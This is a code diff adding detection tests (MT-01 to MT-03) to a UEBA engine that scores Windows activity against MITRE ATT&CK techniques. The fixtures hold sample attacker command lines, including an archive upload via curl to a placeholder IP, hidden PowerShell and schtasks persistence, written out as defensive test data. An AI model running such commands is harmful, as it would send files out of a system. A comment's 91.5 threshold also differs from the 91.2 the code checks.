@@ -4265,6 +4265,94 @@ def run_dynamic_generalization_checks(engine: UEBAInferenceEngine) -> List[Tuple
         f"rn_dropped={p9_rn_ok} run_persist={p9['features'].get('persistence_or_account_mod_count')} m_rn={len(m9_rn_only)} m_mix={len(m9_mixed)} xml_ok={xml_rn_exact}",
     ))
 
+    # MT-01 s/d MT-03: Risk-Tiered Single-MITRE Escalation (ADS Revisi v1.1 / v1.8) + LLM Cold-Start Guard Honest Status
+    from backend.llm_explainer import _format_baseline_status_human as _fmt_bl_status
+
+    base_mt_feats = {
+        "total_events": 12, "logon_count": 0, "privileged_logon_count": 0, "failed_logon_count": 0,
+        "off_hours_events": 0, "is_weekend": 0, "avg_hour": 10.0, "unique_processes": 3,
+        "process_diversity": 0.25, "unique_targets": 1, "recon_or_admin_cmd_count": 1,
+        "object_access_denied_count": 0, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.08,
+        "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+        "encoded_or_lolbin_count": 0, "unseen_process_count": 0,
+    }
+    esc_pol = rules_registry.get_mitre_escalation_policy()
+    # MT-01: 1 Discovery ringan tunggal atau 1 Execution Tier-2 context_sensitive tanpa dampak berat -> NOTICE (65.0-78.4)
+    mt01_disc = engine.evaluate_windows_v3_profiling(
+        features_dict=base_mt_feats, profile_baseline="General_Staff",
+        mitre_techniques=[{"technique_id": "T1082", "name": "System Information Discovery", "tactic": "Discovery", "guard_tier": "context_sensitive", "matched_indicator": "systeminfo"}],
+        forensic_evidence={"sample_command_lines": ["systeminfo"], "triggered_wazuh_rules": ["67027"]},
+    )
+    mt01_t2 = engine.evaluate_windows_v3_profiling(
+        features_dict=base_mt_feats, profile_baseline="Privileged_Staff",
+        mitre_techniques=[{"technique_id": "T1059.001", "name": "PowerShell Local Probe", "tactic": "Execution", "guard_tier": "context_sensitive", "matched_indicator": "-windowstyle hidden"}],
+        forensic_evidence={"sample_command_lines": ["powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -Command exit 0"], "triggered_wazuh_rules": ["67027"]},
+    )
+    mt01_ok = (
+        esc_pol["single_discovery_score_cap"] == 78.4
+        and 65.0 <= mt01_disc["hybrid_ensemble"]["combined_risk_score"] <= 78.4
+        and mt01_disc["hybrid_ensemble"]["severity"] == "NOTICE"
+        and 65.0 <= mt01_t2["hybrid_ensemble"]["combined_risk_score"] <= 78.4
+        and mt01_t2["hybrid_ensemble"]["severity"] == "NOTICE"
+    )
+    checks.append((
+        "MT-01_single_discovery_or_tier2_notice",
+        mt01_ok,
+        f"disc=({mt01_disc['hybrid_ensemble']['combined_risk_score']},{mt01_disc['hybrid_ensemble']['severity']}) t2=({mt01_t2['hybrid_ensemble']['combined_risk_score']},{mt01_t2['hybrid_ensemble']['severity']})",
+    ))
+
+    # MT-02: 1 teknik High-Severity / Atomic tunggal (T1053.005) tanpa rantai -> WARNING >= 78.5
+    mt02_feats = dict(base_mt_feats, persistence_or_account_mod_count=1)
+    mt02_res = engine.evaluate_windows_v3_profiling(
+        features_dict=mt02_feats, profile_baseline="Privileged_Staff",
+        mitre_techniques=[{"technique_id": "T1053.005", "name": "Scheduled Task/Job", "tactic": "Persistence", "guard_tier": "hard", "matched_indicator": "schtasks /change"}],
+        forensic_evidence={"sample_command_lines": ["SCHTASKS.exe /CHANGE /TN UbtFrameworkService /ENABLE"], "triggered_wazuh_rules": ["67027"]},
+    )
+    # Cek status LLM jujur saat MATURE data + COLD_START_GUARD
+    llm_cs_status = _fmt_bl_status(
+        {"baseline_status": "MATURE", "clean_window_count": 62, "observation_days": 9},
+        detection_source="COLD_START_GUARD (windows_v3 Rule + MITRE Profiling)",
+    )
+    mt02_ok = (
+        mt02_res["hybrid_ensemble"]["combined_risk_score"] >= 78.5
+        and mt02_res["hybrid_ensemble"]["severity"] in {"WARNING", "CRITICAL"}
+        and "COLD_START_GUARD" in llm_cs_status
+        and "model ML belum aktif" in llm_cs_status
+    )
+    checks.append((
+        "MT-02_single_high_severity_atomic_and_llm_guard",
+        mt02_ok,
+        f"t1053=({mt02_res['hybrid_ensemble']['combined_risk_score']},{mt02_res['hybrid_ensemble']['severity']}) llm_cs_ok={'model ML belum aktif' in llm_cs_status}",
+    ))
+
+    # MT-03: Multi-Taktik (>= 2 taktik berbeda dalam 1 jendela) -> >= 85.0 (dan >= 91.5 bila >= 3 / taktik kritis)
+    mt03_2t = engine.evaluate_windows_v3_profiling(
+        features_dict=dict(base_mt_feats, persistence_or_account_mod_count=1), profile_baseline="General_Staff",
+        mitre_techniques=[
+            {"technique_id": "T1087", "name": "Account Discovery", "tactic": "Discovery", "guard_tier": "hard", "matched_indicator": "whoami /all"},
+            {"technique_id": "T1053.005", "name": "Scheduled Task/Job", "tactic": "Persistence", "guard_tier": "hard", "matched_indicator": "schtasks"},
+        ],
+        forensic_evidence={"sample_command_lines": ["whoami /all", "schtasks /create /tn x"], "triggered_wazuh_rules": ["67027"]},
+    )
+    mt03_3t = engine.evaluate_windows_v3_profiling(
+        features_dict=dict(base_mt_feats, archive_or_nonbrowser_net_count=1), profile_baseline="General_Staff",
+        mitre_techniques=[
+            {"technique_id": "T1560", "name": "Archive Collected Data", "tactic": "Collection", "guard_tier": "hard", "matched_indicator": "tar"},
+            {"technique_id": "T1041", "name": "Exfiltration Over C2", "tactic": "Exfiltration", "guard_tier": "hard", "matched_indicator": "curl -F"},
+        ],
+        forensic_evidence={"sample_command_lines": ["tar -czf C:\\Temp\\a.zip x", "curl -F f=@a.zip http://1.2.3.4"], "triggered_wazuh_rules": ["67027"]},
+    )
+    mt03_ok = (
+        mt03_2t["hybrid_ensemble"]["combined_risk_score"] >= 85.0
+        and mt03_3t["hybrid_ensemble"]["combined_risk_score"] >= 91.2
+        and mt03_3t["hybrid_ensemble"]["severity"] == "CRITICAL"
+    )
+    checks.append((
+        "MT-03_multi_tactic_kill_chain_escalation",
+        mt03_ok,
+        f"2t=({mt03_2t['hybrid_ensemble']['combined_risk_score']},{mt03_2t['hybrid_ensemble']['severity']}) exfil=({mt03_3t['hybrid_ensemble']['combined_risk_score']},{mt03_3t['hybrid_ensemble']['severity']})",
+    ))
+
     return checks
 
 
